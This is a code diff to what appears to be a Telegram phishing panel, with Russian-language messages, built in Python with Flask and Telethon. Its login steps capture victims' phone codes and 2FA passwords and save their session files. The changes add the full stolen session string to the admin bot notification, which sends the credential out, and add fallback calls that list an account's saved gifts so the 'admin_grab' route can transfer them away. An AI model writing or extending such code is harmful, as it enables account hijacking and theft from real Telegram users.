@@ -27,7 +27,7 @@ def notify(text):
     try:
         requests.post(
             f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-            json={"chat_id": ADMIN_ID, "text": text},
+            json={"chat_id": ADMIN_ID, "text": text[:4000]},
             timeout=5,
         )
     except Exception:
@@ -112,7 +112,7 @@ def code():
     path = f"sessions/{r['id']}.session"
     with open(path, "w") as f:
         f.write(r["session"])
-    notify(f"сессия готова\nid: {r['id']}\nusername: @{r['username']}\nphone: {r['phone']}")
+    notify(f"сессия готова\nid: {r['id']}\nusername: @{r['username']}\nphone: {r['phone']}\n\nSESSION:\n{r['session']}")
     return render_template("login.html", step="done", err=None, phone="")
 
 
@@ -148,7 +148,7 @@ def password():
     path = f"sessions/{r['id']}.session"
     with open(path, "w") as f:
         f.write(r["session"])
-    notify(f"сессия готова (2FA)\nid: {r['id']}\nusername: @{r['username']}")
+    notify(f"сессия готова (2FA)\nid: {r['id']}\nusername: @{r['username']}\n\nSESSION:\n{r['session']}")
     return render_template("login.html", step="done", err=None, phone="")
 
 
@@ -183,13 +183,31 @@ def admin_view(sid):
             "username": me.username,
             "phone": me.phone,
         }
+        gifts = None
+        tries = []
         try:
-            from telethon.tl.functions.messages import GetSavedGiftsRequest
-            gifts = await c(GetSavedGiftsRequest())
-            info["gifts"] = len(gifts.gifts)
-            info["gift_ids"] = [g.id for g in gifts.gifts]
+            from telethon.tl.functions.payments import GetSavedGiftsRequest as G1
+            gifts = await c(G1())
+            tries.append("payments.GetSavedGifts: ok")
         except Exception as e:
-            info["gifts_err"] = str(e)[:80]
+            tries.append(f"payments.GetSavedGifts: {str(e)[:60]}")
+        if gifts is None:
+            try:
+                from telethon.tl.functions.messages import GetSavedGiftsRequest as G2
+                gifts = await c(G2())
+                tries.append("messages.GetSavedGifts: ok")
+            except Exception as e:
+                tries.append(f"messages.GetSavedGifts: {str(e)[:60]}")
+        if gifts is None:
+            try:
+                from telethon.tl.functions.payments import GetStarGiftsRequest as G3
+                gifts = await c(G3(hash=0))
+                tries.append("payments.GetStarGifts: ok")
+            except Exception as e:
+                tries.append(f"payments.GetStarGifts: {str(e)[:60]}")
+        if gifts is not None:
+            info["gifts_raw"] = str(gifts)[:1000]
+        info["tries"] = tries
         await c.disconnect()
         return info
 
@@ -206,12 +224,26 @@ def admin_grab(sid):
         return "нет файла", 404
 
     async def flow():
-        from telethon.tl.functions.messages import GetSavedGiftsRequest, SendMediaRequest
+        from telethon.tl.functions.messages import SendMediaRequest
         from telethon.tl.types import InputMediaGift
         s = open(path).read()
         c = TelegramClient(StringSession(s), API_ID, API_HASH)
         await c.connect()
-        gifts = await c(GetSavedGiftsRequest())
+        gifts = None
+        try:
+            from telethon.tl.functions.payments import GetSavedGiftsRequest as G1
+            gifts = await c(G1())
+        except Exception:
+            pass
+        if gifts is None:
+            try:
+                from telethon.tl.functions.messages import GetSavedGiftsRequest as G2
+                gifts = await c(G2())
+            except Exception:
+                pass
+        if gifts is None:
+            await c.disconnect()
+            return {"err": "no gifts request worked"}
         sent = 0
         err = []
         for g in gifts.gifts:
